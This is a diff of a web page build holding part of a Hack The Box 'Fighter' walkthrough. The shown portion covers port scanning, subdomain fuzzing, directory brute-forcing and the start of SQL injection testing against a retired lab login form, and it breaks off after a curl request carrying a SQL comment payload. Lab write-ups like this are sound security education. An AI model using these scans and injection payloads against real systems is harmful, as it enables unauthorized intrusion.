@@ -1,34 +1,34 @@
 2:"$Sreact.fragment"
 3:I[7121,[],""]
 4:I[4581,[],""]
-b:"static/chunks/500-fc3b64d9ff4a32a7.js"
-c:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
-d:I[8500,["500","$b","851","$c"],""]
+b:"static/chunks/756-2961afd2408d2d90.js"
+c:"static/chunks/app/writing/%5Bslug%5D/page-2e96565c57eeecec.js"
+d:I[1704,["756","$b","851","$c"],"SiteLink"]
 e:"MobileNavigation"
-f:I[7549,["500","$b","851","$c"],"$e"]
-1b:"ViewportBoundary"
-1c:I[484,[],"$1b"]
-1d:"MetadataBoundary"
-1e:I[484,[],"$1d"]
-1f:"$Sreact.suspense"
+f:I[7549,["756","$b","851","$c"],"$e"]
+1a:"ViewportBoundary"
+1b:I[484,[],"$1a"]
+1c:"MetadataBoundary"
+1d:I[484,[],"$1c"]
+1e:"$Sreact.suspense"
 6:X
 6:C
 7:X
-a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","/research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","prefetch":false,"children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Fighter Walkthrough"}],["$","p",null,{"className":"article-dek","children":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell, a writable scheduled script pivots to another user, and a vulnerable Capcom driver grants SYSTEM access."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Fighter"}],["$","small",null,{"children":"Windows · Insane"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T15:14:00.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/fighter","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ","$L10","$L11"]}]]}]],null,null]}]]}],"$L12"]}],"$L13","$L14"]}],"$L15"]}],"$L16","$L17"],["$L18"],"$L19"]}],"p":"$@1a","v":null,"s":"$7"}}]]
+a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","children":"Projects"}],["$","$Ld","/research",{"href":"/research","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Fighter Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell, a writable scheduled script pivots to another user, and a vulnerable Capcom driver grants SYSTEM access."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Fighter"}],["$","small",null,{"children":["Windows"," · ","Insane"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T15:14:00.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
 8:[["children",{"s":{"n":"slug","t":"d","k":"hackthebox-fighter-walkthrough","s":[]},"h":65632,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@9","v":"$6","s":"$7"},"c":"$Qa"}]]
 1:[["children",{"s":"writing","h":131136,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@5","v":"$6","s":"$7"},"c":"$Q8"}]]
-0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1c",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1e",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1f",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Fighter Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell, a writable scheduled script pivots to another user."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Fighter Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell, a writable scheduled script pivots to another user."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-fighter-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-fighter-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Fighter Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T15:14:00.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T15:14:00.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Fighter Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell, a writable scheduled script pivots to another user."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-fighter-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Fighter Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],"$L20","$L21","$L22","$L23","$L24","$L25"]}]}],null]}],null]}],"p":"$@26","v":null,"s":"$7"}},"a":"$@27","u":"$@28","b":"ddC_RcSmY2laJBHPkFOkc"}
-29:"ArticleReadingGuide"
-2a:I[8945,["500","$b","851","$c"],"$29"]
-2d:I[484,[],"OutletBoundary"]
-2f:I[6869,[],"IconMark"]
+0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Fighter Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Fighter Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-fighter-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-fighter-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-fighter-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Fighter Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T15:14:00.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T15:14:00.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Fighter Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Stacked SQL injection and a database command-execution filter bypass provide a service-account shell..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-fighter-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Fighter Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"16x16 32x32 48x48"}],["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}],["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}],"$L1f","$L20","$L21"]}]}],null]}],null]}],"p":"$@22","v":null,"s":"$7"}},"a":"$@23","u":"$@24","b":"NKzrcSzNK4fmrwwktyfg-"}
+25:I[1869,["756","$b","851","$c"],"Optional"]
+26:"ArticleReadingGuide"
+27:I[8725,["756","$b","851","$c"],"$26"]
+2a:I[484,[],"OutletBoundary"]
+2c:I[6869,[],"IconMark"]
 :HL["/writing/covers/hackthebox-fighter-walkthrough.webp","image",{"fetchPriority":"high"}]
-:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
-10:["$","span",null,{"aria-hidden":"true","children":"↗"}]
-11:["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]
-12:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-fighter-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Fighter machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Fighter machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/fighter","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
-13:["$","div",null,{"className":"article-rule"}]
-2b:T97e4,<blockquote>
+:HL["/_next/static/css/096f4e30bf4f349c.css","style"]
+10:["$","a",null,{"href":"https://www.hackthebox.com/machines/fighter","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]
+11:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-fighter-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Fighter machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Fighter machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/fighter","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
+12:["$","div",null,{"className":"article-rule"}]
+28:Tb0de,<blockquote>
 <p><strong>Target:</strong> 10.129.228.121<br><strong>OS:</strong> Windows Server 2012 R2<br><strong>Difficulty:</strong> Insane<br><strong>Flags:</strong></p>
 <ul>
 <li>User: <code>bb6163[redacted]35934297</code></li>
@@ -52,18 +52,18 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <hr>
 <h2 id="step-1-network-reconnaissance">Step 1: Network Reconnaissance</h2>
 
-<p>We start by discovering what services are running on the target. We use <code>nmap</code> to scan all 65,535 TCP ports.</p>
+<p>We start by discovering what services are running on the target. We use <code class="article-code-short">nmap</code> to scan all 65,535 TCP ports.</p>
 
 <p>Every open port is a potential entry point. A web server might have a vulnerable application. A database might have weak credentials. An SMB share might expose sensitive files. We scan <strong>all ports</strong> because services sometimes run on non-standard ports to "hide" from casual scans.</p>
 
-<pre tabindex="0" aria-label="bash code or terminal block 1"><code class="language-bash" data-language="bash"># Full port scan (SYN stealth scan, fast)
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 1"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Full port scan (SYN stealth scan, fast)
 sudo nmap -Pn -sS -p- --min-rate=5000 10.129.228.121
 
 # Service version detection on discovered port
 sudo nmap -Pn -sC -sV -p80 10.129.228.121
 </code></pre>
 <h3 id="the-results">The Results</h3>
-<pre tabindex="0" aria-label="Code or terminal block 2"><code>PORT   STATE SERVICE VERSION
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 2"><span class="article-code-toolbar" data-language="text"></span><code>PORT   STATE SERVICE VERSION
 80/tcp open  http    Microsoft IIS httpd 8.5
 |_http-server-header: Microsoft-IIS/8.5
 |_http-title: StreetFighter Club
@@ -73,7 +73,7 @@ Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
 </code></pre>
 
 <p><strong>Only one port open.</strong> On Hack The Box, this is common. It means our entry point is almost certainly the web server. IIS 8.5 tells us this is likely <strong>Windows Server 2012 R2</strong>. This OS knowledge becomes critical later when we exploit the Capcom driver - we need to know what exploits are compatible.</p>
-<p>The <code>TRACE</code> method being available is a minor information disclosure (XST attack potential), but not our main path.</p>
+<p>The <code class="article-code-short">TRACE</code> method being available is a minor information disclosure (XST attack potential), but not our main path.</p>
 <hr>
 <h2 id="step-2-web-enumeration-and-subdomain-discovery">Step 2: Web Enumeration &amp; Subdomain Discovery</h2>
 
@@ -81,7 +81,7 @@ Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
 
 <p>Modern web applications often use <strong>virtual hosts</strong> (vhosts) to serve different content on the same IP address. The main site might be a decoy, while a subdomain hosts the actual application. The hint on the homepage about "members" and "knowing the link" is a dead giveaway.</p>
 
-<pre tabindex="0" aria-label="bash code or terminal block 3"><code class="language-bash" data-language="bash"># Add domain to /etc/hosts so our browser resolves it
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 3"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Add domain to /etc/hosts so our browser resolves it
 echo "10.129.228.121 streetfighterclub.htb members.streetfighterclub.htb" | sudo tee -a /etc/hosts
 
 # Fuzz for subdomains using wfuzz
@@ -94,26 +94,26 @@ wfuzz -u http://streetfighterclub.htb -H "Host: FUZZ.streetfighterclub.htb" \
 <blockquote>
 <p>"We're currently redesigning our website streetfighterclub.htb for a new modern look and functionality. The new site should be up and running soon. Meanwhile our "old" members site is still available for our registered members (p.s you know the link...)"</p>
 </blockquote>
-<p><code>wfuzz</code> discovers:</p>
-<pre tabindex="0" aria-label="Code or terminal block 4"><code>000000134:   403        29 L     92 W     1233 Ch     "members"
+<p><code class="article-code-short">wfuzz</code> discovers:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 4"><span class="article-code-toolbar" data-language="text"></span><code>000000134:   403        29 L     92 W     1233 Ch     "members"
 </code></pre>
 
 <p><strong>The hint is the attack vector.</strong> The phrase "you know the link" is classic CTF/box design - it tells you that the path isn't obvious and needs to be discovered. The <code>403 Forbidden</code> on <code>members.streetfighterclub.htb</code> means the subdomain exists but we can't access the root. We need to <strong>brute-force directories</strong> on this subdomain.</p>
-<p>A <code>403</code> is actually <strong>good news</strong>- it confirms the vhost is configured and serving something. A non-existent subdomain would return the same content as the main site (or a different error).</p>
+<p>A <code class="article-code-short">403</code> is actually <strong>good news</strong>- it confirms the vhost is configured and serving something. A non-existent subdomain would return the same content as the main site (or a different error).</p>
 <hr>
 <h2 id="step-3-finding-the-login-page">Step 3: Finding the Login Page</h2>
 
 <p>We run a directory brute-force scan on the members subdomain to find hidden pages.</p>
 
-<p>Web servers have default behaviors. IIS servers often host <code>.asp</code> and <code>.aspx</code> files. The <code>403</code> on the root of <code>members</code> suggests there's content behind it, but we need to guess the path.</p>
+<p>Web servers have default behaviors. IIS servers often host <code class="article-code-short">.asp</code> and <code class="article-code-short">.aspx</code> files. The <code class="article-code-short">403</code> on the root of <code class="article-code-short">members</code> suggests there's content behind it, but we need to guess the path.</p>
 
-<pre tabindex="0" aria-label="bash code or terminal block 5"><code class="language-bash" data-language="bash">feroxbuster -u http://members.streetfighterclub.htb \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 5"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">feroxbuster -u http://members.streetfighterclub.htb \
   -x aspx,asp,html \
   -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories-lowercase.txt \
   --no-recursion
 </code></pre>
 <h3 id="the-results-3">The Results</h3>
-<pre tabindex="0" aria-label="Code or terminal block 6"><code>301      GET        2l       10w      164c http://members.streetfighterclub.htb/old =&gt; http://members.streetfighterclub.htb/old/
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 6"><span class="article-code-toolbar" data-language="text"></span><code>301      GET        2l       10w      164c http://members.streetfighterclub.htb/old =&gt; http://members.streetfighterclub.htb/old/
 200      GET       58l      129w     1821c http://members.streetfighterclub.htb/old/login.asp
 302      GET        2l       10w      130c http://members.streetfighterclub.htb/old/welcome.asp =&gt; Login.asp
 302      GET        2l       10w      130c http://members.streetfighterclub.htb/old/verify.asp =&gt; login.asp
@@ -121,11 +121,11 @@ wfuzz -u http://streetfighterclub.htb -H "Host: FUZZ.streetfighterclub.htb" \
 
 <p><strong>Patterns reveal architecture.</strong> We see:</p>
 <ul>
-<li><code>login.asp</code> : the entry point</li>
-<li><code>verify.asp</code> : likely handles the POST request</li>
-<li><code>welcome.asp</code> : likely the post-login page</li>
+<li><code>login.asp</code>: the entry point</li>
+<li><code>verify.asp</code>: likely handles the POST request</li>
+<li><code>welcome.asp</code>: likely the post-login page</li>
 </ul>
-<p>The <code>302</code> redirects tell us the flow: <code>login.asp</code> → POST to <code>verify.asp</code> → redirect to <code>welcome.asp</code> (or back to <code>login.asp</code> on failure).</p>
+<p>The <code class="article-code-short">302</code> redirects tell us the flow: <code>login.asp</code> → POST to <code>verify.asp</code> → redirect to <code>welcome.asp</code> (or back to <code>login.asp</code> on failure).</p>
 <p>We now know we're dealing with <strong>Classic ASP</strong> (not ASP.NET), which historically has had many SQL injection vulnerabilities because developers often concatenated user input directly into SQL queries.</p>
 <hr>
 <h2 id="step-4-discovering-sql-injection">Step 4: Discovering SQL Injection</h2>
@@ -134,8 +134,8 @@ wfuzz -u http://streetfighterclub.htb -H "Host: FUZZ.streetfighterclub.htb" \
 
 <p>Login forms are prime targets for SQL injection because they almost always query a database to validate credentials. If the query is constructed unsafely, we can manipulate it.</p>
 <h3 id="the-analysis">The Analysis</h3>
-<p>Using <code>curl</code> or Burp Suite, we capture the POST request:</p>
-<pre tabindex="0" aria-label="http code or terminal block 7"><code class="language-http" data-language="http">POST /old/verify.asp HTTP/1.1
+<p>Using <code class="article-code-short">curl</code> or Burp Suite, we capture the POST request:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="http code, block 7"><span class="article-code-toolbar" data-language="http"></span><code class="language-http" data-language="http">POST /old/verify.asp HTTP/1.1
 Host: members.streetfighterclub.htb
 Content-Type: application/x-www-form-urlencoded
 
@@ -143,68 +143,68 @@ username=admin&amp;password=REDACTED&amp;logintype=2&amp;rememberme=ON&amp;B1=Lo
 </code></pre>
 <p>We notice:</p>
 <ul>
-<li><code>username</code> and <code>password</code> are base64-encoded in the response cookies</li>
+<li><code class="article-code-short">username</code> and <code class="article-code-short">password</code> are base64-encoded in the response cookies</li>
 <li><code>logintype=2</code> (user login), <code>logintype=1</code> (administrator login)</li>
 </ul>
 <h3 id="testing-for-sql-injection">Testing for SQL Injection</h3>
-<p>We test each parameter. The <code>username</code> and <code>password</code> fields reflect our input in cookies but don't seem to cause errors with weird input. However, <code>logintype</code> is different.</p>
+<p>We test each parameter. The <code class="article-code-short">username</code> and <code class="article-code-short">password</code> fields reflect our input in cookies but don't seem to cause errors with weird input. However, <code>logintype</code> is different.</p>
 <p><strong>Test 1: Normal login</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 8"><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 8"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
   -d "username=admin&amp;password=REDACTED&amp;logintype=2&amp;rememberme=ON&amp;B1=LogIn" \
   -o /dev/null -w "%{http_code}\n"
 # Returns: 302
 </code></pre>
 <p><strong>Test 2: SQL comment syntax</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 9"><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 9"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
   -d "username=admin&amp;password=REDACTED&amp;logintype=1--+-x&amp;rememberme=ON&amp;B1=LogIn" \
